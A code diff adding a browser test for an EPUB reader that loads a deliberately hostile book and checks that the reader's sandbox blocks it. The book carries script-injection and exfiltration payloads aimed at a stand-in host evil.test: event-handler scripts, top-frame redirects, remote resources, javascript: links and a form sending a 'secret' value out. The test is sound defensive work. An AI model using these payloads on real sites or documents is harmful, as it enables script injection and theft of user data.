@@ -478,6 +478,55 @@ it("reads a book by its chapters, contents and links, and nothing in it runs or 
     .toHaveTextContent("A side note");
 });
 
+it("keeps a hostile book from running scripts, using the network or leaving its frame", async () => {
+  const evil = "https://evil.test";
+  const { host } = open(
+    "hostile.epub",
+    bookFile([
+      {
+        Title: "Trap",
+        Head: `<base href="${evil}/"/><meta http-equiv="refresh" content="0;url=${evil}/refresh"/><link rel="stylesheet" href="${evil}/sheet.css"/><script src="${evil}/head.js"></script><style>@import url("${evil}/import.css"); @font-face { font-family: Spy; src: url(${evil}/font.woff2) } body { background: url(${evil}/rule.png); font-family: Spy }</style>`,
+        Body: `<h1 onclick="parent.document.title = 'ran'" onmouseover="parent.document.title = 'ran'">Trap</h1>
+<script>parent.document.title = "ran"; top.location = "${evil}/script"</script>
+<p style="background: url(${evil}/inline.png)">Styled</p>
+<img src="${evil}/image.png" srcset="${evil}/set.png 2x" onerror="parent.document.title = 'ran'" alt="picture"/>
+<video src="${evil}/film.mp4" poster="${evil}/poster.png" autoplay="autoplay"></video>
+<audio src="${evil}/sound.mp3" autoplay="autoplay"></audio>
+<iframe src="${evil}/frame"></iframe><object data="${evil}/object.png" type="image/png">object</object><embed src="${evil}/embed"/>
+<svg xmlns="http://www.w3.org/2000/svg" xmlns:xlink="http://www.w3.org/1999/xlink" width="20" height="20" onload="parent.document.title = 'ran'"><script>parent.document.title = "ran"</script><image href="${evil}/svg.png" xlink:href="${evil}/xlink.png" width="9" height="9"/><foreignObject><iframe xmlns="http://www.w3.org/1999/xhtml" src="${evil}/foreign"></iframe></foreignObject></svg>
+<form action="${evil}/form" target="_top"><input name="q" value="secret"/><button type="submit">Send</button></form>
+<p><a href="javascript:parent.document.title='ran'">Script link</a> <a href="${evil}/top" target="_top" ping="${evil}/ping">Top link</a> <a href="data:text/html,ran">Data link</a></p>`,
+      },
+    ]),
+  );
+  document.title = "untouched";
+  const address = location.href;
+  const opened = vi.spyOn(window, "open").mockReturnValue(null);
+  const inner = await chapter(host, "Trap");
+  const frame = page.frameLocator(page.getByTitle(/^hostile\.epub: /));
+
+  await frame.getByRole("heading", { name: "Trap" }).click();
+  await frame.getByText("Script link").click();
+  await frame.getByText("Data link").click();
+  expect(frame.getByRole("button", { name: "Send" }).element()).toBeDisabled();
+  expect(opened).not.toHaveBeenCalled();
+
+  const website = inner.querySelector<HTMLElement>("a[data-epub-external]")!;
+  website.click();
+  expect(opened).not.toHaveBeenCalled();
+  await frame.getByRole("link", { name: "Top link" }).click();
+  expect(opened.mock.calls).toEqual([[`${evil}/top`, "_blank", "noopener,noreferrer"]]);
+
+  expect(host.querySelector("iframe")!.contentDocument).toBe(inner);
+  expect(inner.URL).toBe("about:srcdoc");
+  expect(document.title).toBe("untouched");
+  expect(location.href).toBe(address);
+  const loaded = inner.defaultView!.performance.getEntriesByType("resource");
+  expect(loaded.filter((entry) => entry.name.includes("evil.test"))).toEqual([]);
+  website.removeAttribute("data-epub-external");
+  expect(inner.documentElement.outerHTML).not.toContain("evil.test");
+});
+
 it("fits a fixed-layout page to the panel, and turns a right-to-left book the other way", async () => {
   const { host } = open(
     "comic.epub",
